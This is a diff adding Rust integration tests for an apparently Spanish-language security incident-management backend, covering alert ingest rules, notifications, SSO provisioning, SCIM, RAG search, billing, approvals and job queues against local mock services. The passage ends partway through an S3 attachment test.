@@ -1,4 +1,4 @@
-use axum::body::{to_bytes, Body};
+use axum::body::{to_bytes, Body, Bytes};
 use axum::http::{Request, Response, StatusCode};
 use axum::response::IntoResponse;
 use axum::Router;
@@ -13,6 +13,7 @@ use serde_json::{json, Value};
 use sqlx::postgres::PgPoolOptions;
 use std::sync::{Arc, Mutex};
 use std::time::{SystemTime, UNIX_EPOCH};
+use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tower::ServiceExt;
 use uuid::Uuid;
 
@@ -47,6 +48,17 @@ fn config_with(database_url: String) -> Config {
             .to_string(),
         llm: None,
         oidc: None,
+        s3: None,
+        billing_currency: "usd".to_string(),
+        automatic_tax: false,
+        netflow_listen: None,
+        netflow_default_company: None,
+        forensic_seal_key: None,
+        forensic_worm_retention_days: 30,
+        forensic_worm_mode: "GOVERNANCE".to_string(),
+        syslog_udp_listen: None,
+        syslog_tcp_listen: None,
+        syslog_default_company: None,
     }
 }
 
@@ -3448,6 +3460,7 @@ async fn llm_analysis_records_usage_filters_ids_and_falls_back() {
         monthly_token_budget: 1000,
         input_usd_per_1m: 1.0,
         output_usd_per_1m: 2.0,
+        embedding_model: None,
     });
     let state = test_state_with(config).await;
     let pool = state.pool.clone();
@@ -3796,6 +3809,10 @@ async fn oidc_sso_login_flow_works() {
         client_id: "client-1".to_string(),
         client_secret: "secret-1".to_string(),
         redirect_url: "http://127.0.0.1:3000/api/auth/sso/callback".to_string(),
+        auto_provision: false,
+        jit_company_id: None,
+        default_role: "lector".to_string(),
+        group_role_map: std::collections::HashMap::new(),
     });
     let state = test_state_with(config).await;
     let app = app(state);
@@ -4171,4 +4188,4395 @@ async fn company_export_delete_cleanup_and_openapi_work() {
     assert!(spec["paths"]["/api/incidents"]["get"].is_object());
     assert!(spec["paths"]["/api/billing/change-plan"]["post"].is_object());
     assert!(spec["paths"]["/scim/v2/Users"]["post"].is_object());
+}
+
+#[tokio::test]
+async fn ingest_rules_apply_tags_and_correlate_alerts() {
+    let state = test_state().await;
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/ingest-rules",
+            Some(json!({
+                "name": "Fuerza bruta",
+                "source": "wazuh",
+                "title_contains": "fuerza bruta",
+                "severity_override": "alta",
+                "tags": ["bruteforce", "critico"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/keys",
+            Some(json!({"name": "Wazuh"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let key = json_body(res).await["key"].as_str().unwrap().to_string();
+    let headers = vec![("authorization", format!("Bearer {key}"))];
+    let event = json!({
+        "id": "wazuh-group-1",
+        "rule": {"description": "Fuerza bruta SSH detectada", "level": 10},
+        "agent": {"name": "srv-1"},
+        "full_log": "Failed password"
+    });
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/integrations/wazuh/events",
+        headers.clone(),
+        Some(event.clone()),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let created = json_body(res).await;
+    assert_eq!(created["grouped"], false);
+    let incident_id = created["incident_id"].as_str().unwrap().to_string();
+
+    let res = send_with_headers(
+        &app,
+        "GET",
+        &format!("/api/incidents/{incident_id}"),
+        headers.clone(),
+        None,
+    )
+    .await;
+    let detail = json_body(res).await;
+    assert_eq!(detail["incident"]["severity"], "alta");
+    assert_eq!(detail["incident"]["tags"], json!(["bruteforce", "critico"]));
+
+    let mut second = event;
+    second["id"] = json!("wazuh-group-2");
+    second["full_log"] = json!("Failed password repetido");
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/integrations/wazuh/events",
+        headers.clone(),
+        Some(second),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+    let grouped = json_body(res).await;
+    assert_eq!(grouped["grouped"], true);
+    assert_eq!(grouped["incident_id"], incident_id);
+
+    let res = send_with_headers(
+        &app,
+        "GET",
+        &format!("/api/incidents/{incident_id}"),
+        headers,
+        None,
+    )
+    .await;
+    let detail = json_body(res).await;
+    assert_eq!(detail["evidences"].as_array().unwrap().len(), 2);
+}
+
+#[tokio::test]
+async fn notification_channels_deliver_slack_and_email() {
+    let received: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let emails: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let mock_received = received.clone();
+    let mock_emails = emails.clone();
+    let mock_app = Router::new()
+        .route(
+            "/hook",
+            axum::routing::post(move |body: String| {
+                let mock_received = mock_received.clone();
+                async move {
+                    mock_received.lock().unwrap().push(body);
+                    StatusCode::OK
+                }
+            }),
+        )
+        .route(
+            "/emails",
+            axum::routing::post(move |body: String| {
+                let mock_emails = mock_emails.clone();
+                async move {
+                    mock_emails.lock().unwrap().push(body);
+                    axum::Json(json!({"id": "email_notif"}))
+                }
+            }),
+        );
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, mock_app).await.unwrap();
+    });
+
+    let url = base_url();
+    let mut config = config_with(url);
+    config.email = Some(backend::config::EmailConfig {
+        api_key: "re_test".to_string(),
+        from: "Sentinel <no-reply@sentinel.test>".to_string(),
+        api_base: format!("http://{addr}"),
+    });
+    let state = test_state_with(config).await;
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/notification-channels",
+            Some(json!({
+                "kind": "slack",
+                "destination": format!("http://{addr}/hook"),
+                "events": ["decision.created"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let channel_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/notification-channels",
+            Some(json!({
+                "kind": "email",
+                "destination": "avisos@acme.test",
+                "events": ["decision.created"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents/INC-001/decisions",
+            Some(json!({
+                "action": "confirmar",
+                "reason": "Decisión para notificaciones",
+                "evidence_ids": ["EV-001"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let slack = received.lock().unwrap().clone();
+    assert_eq!(slack.len(), 1);
+    assert!(slack[0].contains("decision.created"));
+    assert!(slack[0].contains("Decisión para notificaciones"));
+    let mail = emails.lock().unwrap().clone();
+    assert!(mail
+        .iter()
+        .any(|body| body.contains("avisos@acme.test") && body.contains("decision.created")));
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/notification-channels/{channel_id}/test"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert_eq!(json_body(res).await["status"], "delivered");
+}
+
+#[tokio::test]
+async fn sso_jit_provisioning_and_group_role_mapping_work() {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    let base = format!("http://{addr}");
+    let discovery = base.clone();
+    let mock_app = Router::new()
+        .route(
+            "/.well-known/openid-configuration",
+            axum::routing::get(move || {
+                let base = discovery.clone();
+                async move {
+                    axum::Json(json!({
+                        "issuer": base,
+                        "authorization_endpoint": format!("{base}/authorize"),
+                        "token_endpoint": format!("{base}/token"),
+                        "userinfo_endpoint": format!("{base}/userinfo")
+                    }))
+                }
+            }),
+        )
+        .route(
+            "/token",
+            axum::routing::post(|_body: String| async move {
+                axum::Json(json!({"access_token": "jit_token"}))
+            }),
+        )
+        .route(
+            "/userinfo",
+            axum::routing::get(|| async {
+                axum::Json(json!({
+                    "email": "jit@acme.test",
+                    "name": "Usuario JIT",
+                    "groups": ["analistas"]
+                }))
+            }),
+        );
+    tokio::spawn(async move {
+        axum::serve(listener, mock_app).await.unwrap();
+    });
+
+    let url = base_url();
+    let mut config = config_with(url);
+    let mut group_map = std::collections::HashMap::new();
+    group_map.insert("analistas".to_string(), "analista".to_string());
+    config.oidc = Some(backend::config::OidcConfig {
+        issuer: base,
+        client_id: "c".to_string(),
+        client_secret: "s".to_string(),
+        redirect_url: "http://127.0.0.1:3000/api/auth/sso/callback".to_string(),
+        auto_provision: true,
+        jit_company_id: Some("ACME-001".to_string()),
+        default_role: "lector".to_string(),
+        group_role_map: group_map,
+    });
+    let state = test_state_with(config).await;
+    let pool = state.pool.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(request("GET", "/api/auth/sso/start", &[], None))
+        .await
+        .unwrap();
+    let location = res
+        .headers()
+        .get("location")
+        .unwrap()
+        .to_str()
+        .unwrap()
+        .to_string();
+    let parsed = reqwest::Url::parse(&location).unwrap();
+    let state_token = parsed
+        .query_pairs()
+        .find(|(key, _)| key == "state")
+        .map(|(_, value)| value.to_string())
+        .unwrap();
+    let res = app
+        .clone()
+        .oneshot(request(
+            "GET",
+            &format!("/api/auth/sso/callback?code=abc&state={state_token}"),
+            &[],
+            None,
+        ))
+        .await
+        .unwrap();
+    assert!(res.status().is_redirection());
+    let row: Option<(String, String, bool)> = sqlx::query_as(
+        "SELECT company_id, role, is_active FROM users WHERE email = 'jit@acme.test'",
+    )
+    .fetch_optional(&pool)
+    .await
+    .unwrap();
+    assert_eq!(
+        row,
+        Some(("ACME-001".to_string(), "analista".to_string(), true))
+    );
+    let audit: i64 = sqlx::query_scalar(
+        "SELECT COUNT(*) FROM audit_logs WHERE action = 'auth.sso_provisioned' AND company_id = 'ACME-001'",
+    )
+    .fetch_one(&pool)
+    .await
+    .unwrap();
+    assert_eq!(audit, 1);
+}
+
+#[tokio::test]
+async fn scim_groups_lifecycle_works() {
+    let state = test_state().await;
+    let app = app(state);
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/scim/tokens",
+            Some(json!({"name": "Grupos"})),
+        ))
+        .await
+        .unwrap();
+    let token = json_body(res).await["token"].as_str().unwrap().to_string();
+    let headers = vec![("authorization", format!("Bearer {token}"))];
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/scim/v2/Groups",
+        headers.clone(),
+        Some(json!({
+            "displayName": "SOC",
+            "members": [{"value": "USR-ACME-ANALYST"}]
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let group = json_body(res).await;
+    let group_id = group["id"].as_str().unwrap().to_string();
+    assert_eq!(group["members"][0]["value"], "USR-ACME-ANALYST");
+
+    let res = send_with_headers(&app, "GET", "/scim/v2/Groups", headers.clone(), None).await;
+    assert_eq!(json_body(res).await["totalResults"], 1);
+
+    let res = send_with_headers(
+        &app,
+        "PATCH",
+        &format!("/scim/v2/Groups/{group_id}"),
+        headers.clone(),
+        Some(json!({
+            "Operations": [
+                {"op": "remove", "path": "members", "value": [{"value": "USR-ACME-ANALYST"}]}
+            ]
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+    assert_eq!(json_body(res).await["members"].as_array().unwrap().len(), 0);
+
+    let res = send_with_headers(
+        &app,
+        "DELETE",
+        &format!("/scim/v2/Groups/{group_id}"),
+        headers,
+        None,
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::NO_CONTENT);
+}
+
+#[tokio::test]
+async fn semantic_search_reindex_related_and_rag_work() {
+    let captured_chat: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let mock_captured = captured_chat.clone();
+    let mock_app = Router::new()
+        .route(
+            "/v1/embeddings",
+            axum::routing::post(|body: String| async move {
+                let payload: Value = serde_json::from_str(&body).unwrap();
+                let inputs: Vec<String> = match payload["input"].clone() {
+                    Value::String(text) => vec![text],
+                    Value::Array(items) => items
+                        .into_iter()
+                        .filter_map(|item| item.as_str().map(str::to_string))
+                        .collect(),
+                    _ => vec![],
+                };
+                let data: Vec<Value> = inputs
+                    .iter()
+                    .map(|text| {
+                        let lower = text.to_lowercase();
+                        let vector = if lower.contains("credencial") || lower.contains("clave") {
+                            vec![1.0, 0.0]
+                        } else if lower.contains("phishing") || lower.contains("finanzas") {
+                            vec![0.0, 1.0]
+                        } else {
+                            vec![0.5, 0.5]
+                        };
+                        json!({"embedding": vector})
+                    })
+                    .collect();
+                axum::Json(json!({"data": data}))
+            }),
+        )
+        .route(
+            "/v1/chat/completions",
+            axum::routing::post(move |body: String| {
+                let mock_captured = mock_captured.clone();
+                async move {
+                    let cited = body
+                        .find("DEC-")
+                        .map(|index| {
+                            body[index..]
+                                .chars()
+                                .take_while(|c| c.is_ascii_alphanumeric() || *c == '-')
+                                .collect::<String>()
+                        })
+                        .unwrap_or_default();
+                    mock_captured.lock().unwrap().push(body);
+                    let content = json!({
+                        "summary": "Resumen RAG con precedentes",
+                        "facts": [{"statement": "Existe precedente similar", "evidence_ids": [cited]}],
+                        "hypotheses": [],
+                        "missing_data": []
+                    })
+                    .to_string();
+                    axum::Json(json!({
+                        "choices": [{"message": {"content": content}}],
+                        "usage": {"prompt_tokens": 50, "completion_tokens": 20}
+                    }))
+                }
+            }),
+        );
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, mock_app).await.unwrap();
+    });
+
+    let url = base_url();
+    let mut config = config_with(url);
+    config.llm = Some(backend::config::LlmConfig {
+        api_key: "test".to_string(),
+        base_url: format!("http://{addr}/v1"),
+        model: "mock-chat".to_string(),
+        monthly_token_budget: 100000,
+        input_usd_per_1m: 0.0,
+        output_usd_per_1m: 0.0,
+        embedding_model: Some("mock-embed".to_string()),
+    });
+    let state = test_state_with(config).await;
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents/INC-002/decisions",
+            Some(json!({
+                "action": "confirmar",
+                "reason": "Credenciales expuestas en repositorio",
+                "evidence_ids": ["EV-003"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let res = app
+        .clone()
+        .oneshot(acme("POST", "/api/search/reindex", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert!(json_body(res).await["indexed"].as_u64().unwrap() >= 5);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            "/api/search?q=credenciales&mode=semantic",
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let semantic = json_body(res).await;
+    assert_eq!(semantic["mode"], "semantic");
+    assert!(semantic["count"].as_u64().unwrap() >= 1);
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/incidents/INC-001/related", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let related = json_body(res).await;
+    assert!(!related["related_decisions"].as_array().unwrap().is_empty());
+
+    let res = app
+        .clone()
+        .oneshot(acme("POST", "/api/incidents/INC-001/analysis/rag", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let rag = json_body(res).await;
+    assert_eq!(rag["analysis"]["summary"], "Resumen RAG con precedentes");
+    assert!(rag["context_documents"].as_u64().unwrap() > 2);
+    let first_fact = &rag["analysis"]["facts"][0];
+    assert!(first_fact["evidence_ids"][0]
+        .as_str()
+        .unwrap()
+        .starts_with("DEC-"));
+    assert!(captured_chat
+        .lock()
+        .unwrap()
+        .iter()
+        .any(|body| body.contains("Decisión histórica")));
+}
+
+#[tokio::test]
+async fn billing_currency_tax_seats_and_invoice_pdf_work() {
+    let calls: Arc<Mutex<Vec<(String, String)>>> = Arc::new(Mutex::new(Vec::new()));
+    let mock_calls = calls.clone();
+    let mock_app = Router::new()
+        .route(
+            "/v1/customers",
+            axum::routing::post(|| async { axum::Json(json!({"id": "cus_adv_1"})) }),
+        )
+        .route(
+            "/v1/checkout/sessions",
+            axum::routing::post({
+                let mock_calls = mock_calls.clone();
+                move |body: String| {
+                    mock_calls
+                        .lock()
+                        .unwrap()
+                        .push(("checkout".to_string(), body));
+                    async move {
+                        axum::Json(
+                            json!({"id": "cs_adv_1", "url": "https://checkout.test/cs_adv_1"}),
+                        )
+                    }
+                }
+            }),
+        )
+        .route(
+            "/v1/subscriptions/sub_adv_1",
+            axum::routing::get(|| async {
+                axum::Json(json!({"id": "sub_adv_1", "items": {"data": [{"id": "si_adv_1"}]}}))
+            })
+            .post({
+                let mock_calls = mock_calls.clone();
+                move |body: String| {
+                    mock_calls
+                        .lock()
+                        .unwrap()
+                        .push(("subscription".to_string(), body));
+                    async move { axum::Json(json!({"id": "sub_adv_1"})) }
+                }
+            }),
+        );
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, mock_app).await.unwrap();
+    });
+
+    let url = base_url();
+    let mut config = config_with(url);
+    config.billing_currency = "eur".to_string();
+    config.automatic_tax = true;
+    config.stripe = Some(StripeConfig {
+        secret_key: "sk_test".to_string(),
+        webhook_secret: "whsec_test".to_string(),
+        product_id: None,
+        price_id: None,
+        api_base: format!("http://{addr}"),
+    });
+    let state = test_state_with(config).await;
+    let pool = state.pool.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/billing/checkout",
+            Some(json!({"plan": "equipo", "billing_cycle": "monthly"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let checkout = json_body(res).await;
+    assert_eq!(checkout["currency"], "eur");
+    assert_eq!(checkout["charge_amount_cents"], 9108);
+    let recorded = calls.lock().unwrap().clone();
+    let checkout_form = &recorded
+        .iter()
+        .find(|(kind, _)| kind == "checkout")
+        .unwrap()
+        .1;
+    assert!(checkout_form.contains("line_items%5B0%5D%5Bprice_data%5D%5Bcurrency%5D=eur"));
+    assert!(checkout_form.contains("line_items%5B0%5D%5Bprice_data%5D%5Bunit_amount%5D=9108"));
+    assert!(checkout_form.contains("automatic_tax%5Benabled%5D=true"));
+    assert!(checkout_form.contains("metadata%5Bcurrency%5D=eur"));
+
+    sqlx::query("UPDATE companies SET stripe_customer_id = 'cus_adv_1' WHERE id = 'ACME-001'")
+        .execute(&pool)
+        .await
+        .unwrap();
+    sqlx::query("UPDATE subscriptions SET stripe_subscription_id = 'sub_adv_1', seats = 10 WHERE company_id = 'ACME-001'")
+        .execute(&pool)
+        .await
+        .unwrap();
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/billing/seats",
+            Some(json!({"seats": 7})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let seats = json_body(res).await;
+    assert_eq!(seats["subscription"]["seats"], 7);
+    let recorded = calls.lock().unwrap().clone();
+    let sub_form = &recorded
+        .iter()
+        .find(|(kind, _)| kind == "subscription")
+        .unwrap()
+        .1;
+    assert!(sub_form.contains("items%5B0%5D%5Bquantity%5D=7"));
+    assert!(sub_form.contains("proration_behavior=create_prorations"));
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/invoices/INV-ACME-001/pdf", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert_eq!(
+        res.headers().get("content-type").unwrap(),
+        "application/pdf"
+    );
+    let bytes = to_bytes(res.into_body(), usize::MAX).await.unwrap();
+    assert!(bytes.starts_with(b"%PDF-1.4"));
+    assert!(String::from_utf8_lossy(&bytes).contains("INV-ACME-001"));
+}
+
+#[tokio::test]
+async fn multilevel_approvals_templates_sla_and_analytics_work() {
+    let state = test_state().await;
+    let pool = state.pool.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/case-templates",
+            Some(json!({
+                "name": "Phishing",
+                "title_prefix": "[PHISH] ",
+                "default_severity": "baja",
+                "default_tags": ["email"],
+                "checklist": ["Revisar remitente", "Revisar enlaces"]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let template_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents",
+            Some(json!({
+                "title": "Correo sospechoso",
+                "severity": "",
+                "summary": "Reporte de usuario",
+                "template_id": template_id
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let incident = json_body(res).await;
+    assert_eq!(incident["title"], "[PHISH] Correo sospechoso");
+    assert_eq!(incident["severity"], "baja");
+    assert_eq!(incident["tags"], json!(["email"]));
+    assert!(incident["sla_due_at"].is_string());
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents/INC-001/proposals",
+            Some(json!({
+                "title": "Aislar servidor",
+                "scope": "Solo el servidor de facturación",
+                "expected_impact": "Reduce exposición",
+                "required_approvals": 2
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let proposal_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme_approver(
+            "POST",
+            &format!("/api/proposals/{proposal_id}/decisions"),
+            Some(json!({"action": "aprobar", "reason": "Primera aprobación"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/proposals", None))
+        .await
+        .unwrap();
+    let proposals = json_body(res).await;
+    let target = proposals
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|proposal| proposal["id"] == proposal_id)
+        .unwrap();
+    assert_eq!(target["status"], "pendiente");
+
+    let res = app
+        .clone()
+        .oneshot(acme_approver(
+            "POST",
+            &format!("/api/proposals/{proposal_id}/decisions"),
+            Some(json!({"action": "aprobar", "reason": "Repetida"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CONFLICT);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/proposals/{proposal_id}/decisions"),
+            Some(json!({"action": "aprobar", "reason": "Segunda aprobación"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/proposals", None))
+        .await
+        .unwrap();
+    let proposals = json_body(res).await;
+    let target = proposals
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|proposal| proposal["id"] == proposal_id)
+        .unwrap();
+    assert_eq!(target["status"], "aprobada");
+
+    sqlx::query("UPDATE incidents SET sla_due_at = NOW() - INTERVAL '1 hour' WHERE id = 'INC-001'")
+        .execute(&pool)
+        .await
+        .unwrap();
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/sla/overdue", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let overdue = json_body(res).await;
+    assert!(overdue
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|item| item["id"] == "INC-001"));
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/analytics/overview", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let overview = json_body(res).await;
+    assert!(overview["overdue_sla"].as_i64().unwrap() >= 1);
+    assert!(overview["active_users"].as_i64().unwrap() >= 3);
+    assert!(overview["incidents_by_status"].is_object());
+}
+
+#[tokio::test]
+async fn reports_audit_export_and_job_queue_work() {
+    let emails: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let mock_emails = emails.clone();
+    let mock_app = Router::new().route(
+        "/emails",
+        axum::routing::post(move |body: String| {
+            let mock_emails = mock_emails.clone();
+            async move {
+                mock_emails.lock().unwrap().push(body);
+                axum::Json(json!({"id": "email_report"}))
+            }
+        }),
+    );
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, mock_app).await.unwrap();
+    });
+
+    let url = base_url();
+    let mut config = config_with(url);
+    config.email = Some(backend::config::EmailConfig {
+        api_key: "re_test".to_string(),
+        from: "Sentinel <no-reply@sentinel.test>".to_string(),
+        api_base: format!("http://{addr}"),
+    });
+    let state = test_state_with(config).await;
+    let state_ref = state.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/reports/schedules",
+            Some(json!({"frequency": "daily", "recipient_email": "jefe@acme.test"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let schedule_id = json_body(res).await["id"].as_str().unwrap().to_string();
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/reports/schedules/{schedule_id}/run"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert_eq!(json_body(res).await["sent"], true);
+    let sent = emails.lock().unwrap().clone();
+    assert!(sent
+        .iter()
+        .any(|body| body.contains("jefe@acme.test") && body.contains("Reporte ejecutivo")));
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin("GET", "/api/reports/executive", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert!(json_body(res).await["metrics"]["decisions_total"].is_number());
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin("GET", "/api/audit-logs/export.csv", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let csv = body_text(res).await;
+    assert!(csv.starts_with('\u{FEFF}'));
+    assert!(csv.contains("report.sent"));
+
+    let job_id =
+        backend::handlers::jobs::enqueue(&state_ref.pool, "maintenance.cleanup", json!({}))
+            .await
+            .unwrap();
+    let processed = backend::handlers::jobs::process_jobs(&state_ref, 5)
+        .await
+        .unwrap();
+    assert!(processed >= 1);
+    let status: String = sqlx::query_scalar("SELECT status FROM jobs WHERE id = $1")
+        .bind(job_id)
+        .fetch_one(&state_ref.pool)
+        .await
+        .unwrap();
+    assert_eq!(status, "done");
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin("GET", "/api/jobs", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert!(json_body(res)
+        .await
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|job| job["job_type"] == "maintenance.cleanup" && job["status"] == "done"));
+
+    // Observabilidad de jobs: resumen, fallos recientes y reintento manual.
+    let failed_job =
+        backend::handlers::jobs::enqueue(&state_ref.pool, "maintenance.cleanup", json!({}))
+            .await
+            .unwrap();
+    sqlx::query(
+        "UPDATE jobs SET status = 'failed', attempts = 3, last_error = 'fallo de prueba'
+         WHERE id = $1",
+    )
+    .bind(failed_job)
+    .execute(&state_ref.pool)
+    .await
+    .unwrap();
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/jobs/summary", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::FORBIDDEN);
+    let res = app
+        .clone()
+        .oneshot(acme_admin("GET", "/api/jobs/summary", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let summary = json_body(res).await;
+    assert!(summary["total"].as_i64().unwrap() >= 2);
+    assert!(summary["by_status"]["failed"].as_i64().unwrap() >= 1);
+    assert!(
+        summary["by_type"]["maintenance.cleanup"]["done"]
+            .as_i64()
+            .unwrap()
+            >= 1
+    );
+    assert!(summary["failures_24h"].as_i64().unwrap() >= 1);
+    assert!(summary["recent_failures"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|job| job["id"] == failed_job && job["last_error"] == "fallo de prueba"));
+    assert!(summary.get("stalled_running").is_some());
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/jobs/{failed_job}/retry"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let retried = json_body(res).await;
+    assert_eq!(retried["status"], "pending");
+    assert_eq!(retried["attempts"], 0);
+    let db_state: (String, i32, Option<String>) =
+        sqlx::query_as("SELECT status, attempts, last_error FROM jobs WHERE id = $1")
+            .bind(failed_job)
+            .fetch_one(&state_ref.pool)
+            .await
+            .unwrap();
+    assert_eq!(db_state.0, "pending");
+    assert_eq!(db_state.1, 0);
+    assert!(db_state.2.is_none());
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/jobs/{failed_job}/retry"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::BAD_REQUEST);
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/jobs/999999999/retry",
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::NOT_FOUND);
+}
+
+#[tokio::test]
+async fn attachments_use_s3_when_configured() {
+    let store: Arc<Mutex<std::collections::HashMap<String, Vec<u8>>>> =
+        Arc::new(Mutex::new(std::collections::HashMap::new()));
+    let auth_headers: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let mock_store = store.clone();
+    let mock_auth = auth_headers.clone();
+    let mock_app = Router::new().route(
+        "/bucket/*key",
+        axum::routing::any(
+            move |method: axum::http::Method,
+                  uri: axum::http::Uri,
+                  headers: axum::http::HeaderMap,
+                  body: Bytes| {
+                let mock_store = mock_store.clone();
+                let mock_auth = mock_auth.clone();
+                async move {
